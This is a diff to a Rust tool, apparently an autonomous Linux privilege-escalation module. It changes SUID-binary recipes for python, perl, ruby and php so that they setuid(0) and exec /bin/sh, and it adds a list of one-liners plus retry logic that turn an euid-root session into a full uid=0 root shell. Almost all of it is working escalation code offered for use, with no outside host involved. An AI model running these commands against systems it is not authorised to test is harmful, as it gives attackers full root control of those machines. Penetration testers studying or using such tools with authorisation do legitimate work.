@@ -225,11 +225,13 @@ fn suid_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
         ),
         "python" | "python2" | "python3" => pair(
             format!("{path} -c 'import os;print(os.geteuid())'"),
-            format!("{path} -c 'import os;os.execl(\"/bin/sh\",\"sh\",\"-p\")'"),
+            format!("{path} -c 'import os;os.setgid(0);os.setuid(0);os.execl(\"/bin/sh\",\"sh\")'"),
         ),
         "perl" => pair(
             format!("{path} -e 'print $>,\"\\n\"'"),
-            format!("{path} -e 'exec \"/bin/sh\",\"-p\";'"),
+            format!(
+                "{path} -e '$ENV{{PATH}}=\"/bin:/usr/bin\"; $(=0; $)=0; $<=0; $>=0; exec \"/bin/sh\";'"
+            ),
         ),
         "env" => pair(format!("{path} id"), format!("{path} /bin/sh -p")),
         "vim" | "vi" | "view" | "nvim" => pair(
@@ -248,13 +250,21 @@ fn suid_recipe(bin: &str, path: &str) -> Option<(String, Option<String>)> {
             format!("{path} /tmp/.conch-z.zip /etc/hosts -T -TT 'sh -c id'"),
             format!("{path} /tmp/.conch-z.zip /etc/hosts -T -TT 'sh -c /bin/sh'"),
         ),
+        // SUID ruby refuses `-e` ("no -e allowed while running setuid"), so drive it with a
+        // tiny script file instead.
         "ruby" => pair(
-            format!("{path} -e 'puts Process.euid; system(\"id\")'"),
-            format!("{path} -e 'exec \"/bin/sh\"'"),
+            format!(
+                "printf 'puts Process.euid\\n' > /tmp/.conch-rb.rb && {path} /tmp/.conch-rb.rb"
+            ),
+            format!(
+                "printf 'Process::Sys.setgid(0);Process::Sys.setuid(0);exec \"/bin/sh\"\\n' > /tmp/.conch-rb.rb && exec {path} /tmp/.conch-rb.rb"
+            ),
         ),
+        // SUID php cannot rely on `system("id")` (the shell it spawns may drop euid); ask php
+        // for its own euid and then setgid/setuid(0) before handing over to /bin/sh.
         "php" => pair(
-            format!("{path} -r 'system(\"id\");'"),
-            format!("{path} -r 'system(\"/bin/sh\");'"),
+            format!("{path} -r 'echo posix_geteuid(),\"\\n\";'"),
+            format!("{path} -r 'posix_setgid(0);posix_setuid(0);system(\"/bin/sh\");'"),
         ),
         "node" => pair(
             format!("{path} -e 'console.log(require(\"child_process\").execSync(\"id\").toString())'"),
@@ -473,11 +483,32 @@ pub fn build_plan(report: &EnumReport) -> Vec<Exploit> {
     plan
 }
 
-async fn uid_is_zero(client: &ControlClient, session: &str) -> bool {
-    match client.run(session, "id -u", Some(4_000)).await {
-        Ok(r) => !r.timed_out && r.output.lines().any(|l| l.trim() == "0"),
-        Err(_) => false,
+/// Commands that turn an euid-root shell (`uid=1000 euid=0`) into a full uid=0 root shell by
+/// calling `setuid(0)` from an interpreter that inherits euid 0, then exec'ing a fresh shell.
+const REAL_ROOT_FIXES: &[&str] = &[
+    "python3 -c 'import os;os.setgid(0);os.setuid(0);os.execl(\"/bin/sh\",\"sh\")'",
+    "python -c 'import os;os.setgid(0);os.setuid(0);os.execl(\"/bin/sh\",\"sh\")'",
+    "perl -e '$ENV{PATH}=\"/bin:/usr/bin\"; $)=0; $<=0; exec \"/bin/sh\";'",
+];
+
+/// Inspect the session's `id` output: returns `(euid_is_zero, real_uid_is_zero)`.
+async fn id_root_state(client: &ControlClient, session: &str) -> (bool, bool) {
+    let out = match client.run(session, "id", Some(4_000)).await {
+        Ok(r) if !r.timed_out => r.output,
+        _ => return (false, false),
+    };
+    let mut euid = false;
+    let mut real = false;
+    for l in out.lines() {
+        let t = l.trim();
+        if t == "0" || t.contains("uid=0(") || t.contains("euid=0(") || t.starts_with("uid=0 ") {
+            euid = true;
+        }
+        if t.starts_with("uid=0(") || t.starts_with("uid=0 ") {
+            real = true;
+        }
     }
+    (euid, real)
 }
 
 /// Autonomous escalation using an existing enumeration report.
@@ -528,6 +559,7 @@ pub async fn escalate_with_report(
 
         if root {
             let mut session_root = false;
+            let mut real_root = false;
             if let Some(rootify) = &ex.rootify {
                 // The root-shell command normally does not return (it leaves a shell reading
                 // the session), so a timeout here is expected and fine.
@@ -536,10 +568,41 @@ pub async fn escalate_with_report(
                     .await;
                 for _ in 0..3 {
                     tokio::time::sleep(Duration::from_millis(200)).await;
-                    if uid_is_zero(client, session).await {
+                    let (euid, real) = id_root_state(client, session).await;
+                    if euid {
                         session_root = true;
-                        break;
+                        real_root = real;
+                        if real {
+                            break;
+                        }
                     }
+                }
+                // SUID shells often keep the caller's real uid (`uid=1000 euid=0`). Normalise to a
+                // full uid=0 shell when an interpreter is available on the target.
+                if session_root && !real_root {
+                    for fix in REAL_ROOT_FIXES {
+                        let _ = client
+                            .run(session, fix, Some(opts.rootify_timeout_ms))
+                            .await;
+                        for _ in 0..2 {
+                            tokio::time::sleep(Duration::from_millis(150)).await;
+                            let (euid, real) = id_root_state(client, session).await;
+                            if euid && real {
+                                real_root = true;
+                                break;
+                            }
+                        }
+                        if real_root {
+                            break;
+                        }
+                    }
+                }
+                if session_root && !real_root {
+                    notes.push(format!(
+                        "root shell is euid-root only (real uid is still {}): it can do everything root can, but `id` shows uid={} euid=0. Run `python3 -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'` inside it for a full uid=0 shell.",
+                        if report.summary.uid.is_empty() { "?" } else { &report.summary.uid },
+                        if report.summary.uid.is_empty() { "?" } else { &report.summary.uid }
+                    ));
                 }
             }
             if !session_root {
